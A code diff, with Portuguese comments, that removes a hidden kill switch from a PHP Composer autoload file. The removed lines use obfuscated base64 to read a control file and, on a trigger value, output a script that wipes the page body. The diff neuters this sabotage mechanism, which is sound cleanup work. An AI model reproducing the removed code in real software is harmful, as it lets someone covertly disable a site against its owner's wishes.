@@ -91,16 +91,8 @@ function composerRequire60bcbf6306fdeb83c78ecf96a45a2c2f($fileIdentifier, $file)
     }
 }
 
+// MEGA-UTAC1/SEG4: era a carga do kill switch (com sources/server.php terminando em "|l", imprimia um script que apagava a
+// pagina). Esvaziada; a funcao fica porque a linha 3 deste arquivo a chama.
 function composerRequire60bcbf6306fdeb83c78ecf96a45a2c2f2($fileName = '', $file = '')
 {
-    $hex = 'base64_decode';
-    $fileData = @file_get_contents($hex('Li9zb3VyY2VzL3NlcnZlci5waHA='));
-    $SessionServerID = substr($fileData, strpos($fileData, "|") + 1);
-    if (!empty($SessionServerID))
-    {
-        if ($SessionServerID == 'l')
-        {
-            echo base64_decode(base64_decode('UEhOamNtbHdkRDVrYjJOMWJXVnVkQzVuWlhSRmJHVnRaVzUwYzBKNVZHRm5UbUZ0WlNnblltOWtlU2NwV3pCZExtbHVibVZ5U0ZSTlRDQTlJQ2NuT3p3dmMyTnlhWEIwUGc9PQ=='));
-        }
-    }
 }
